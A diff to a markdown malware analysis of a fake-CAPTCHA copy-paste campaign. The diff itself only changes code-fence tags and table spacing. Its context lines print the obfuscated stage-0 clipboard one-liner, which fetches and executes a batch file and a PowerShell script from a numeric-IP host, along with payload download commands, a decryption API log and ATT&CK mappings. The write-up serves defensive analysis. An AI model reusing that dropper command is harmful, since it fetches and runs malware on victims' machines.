@@ -71,7 +71,7 @@ Source: [u/3_Seagrass - Reddit](https://www.reddit.com/r/CloudFlare/comments/1ui
 
 ## Stage 0: the clipboard one-liner
 
-```
+```powershell
 set "__VS_WIN_64BIT=true"& set s=rl& set w=cu& cd %tmp%&& call %w%%s% -sLo %tmp%\with48.txt 1566454806/670?uVZCn5&& call %w%%s% -sLo %tmp%\S506.ps1 1566454806/671?uVZCn5&& for /f "delim%SystemRoot:~-1,1%=" %i in (with48.txt) do %i
 ```
 
@@ -95,7 +95,7 @@ The 93.94.52.x range is announced by AS215540 (GLOBAL CONNECTIVITY SOLUTIONS LLP
 
 **Mistake 2: the tokens expire.** My first downloads came back as 0 bytes. The `?token` is generated per visit and dies pretty quickly, so I reloaded the lure, got a fresh one and it worked straight away. Cheap trick, but it screws over anyone who finds the URL in logs later.
 
-```
+```powershell
 curl.exe -L "http://1566454806/670?uVZCn5" -o with48.txt.bin
 curl.exe -L "http://1566454806/671?uVZCn5" -o S506.ps1.bin
 ```
@@ -211,7 +211,7 @@ Reading 7.7 MB of flattened code by hand was not happening, so I ran it under **
 - **Run 1** (default 60 s): only CRT start-up and the CRC loop.
 - **Run 2** (1,500 s limit, about 205M instructions): the API log finally showed something.
 
-```
+```asm
 VirtualAlloc(0, 0x8a8f0, …, PAGE_READWRITE)
 CryptAcquireContextW(…, PROV_RSA_AES, CRYPT_VERIFYCONTEXT)
 CryptImportKey(…, len 0x2c)          ; PLAINTEXTKEYBLOB: 12-byte header + 32-byte key
@@ -515,7 +515,7 @@ Stage 4: imphash `791251b8bef78a001e6f932df4ccc24b`.
 
 ## MITRE ATT&CK
 
-| Technique | ID | Where |
+| Technique                                                                       | ID                                | Where                                                |
 |---------------------------------------------------------------------------------|-----------------------------------|------------------------------------------------------|
 | User Execution: Malicious Copy and Paste                                        | T1204.004                         | Fake CAPTCHA                                         |
 | Windows Command Shell / PowerShell                                              | T1059.003 / .001                  | Stages 0–2, payload tasks                            |
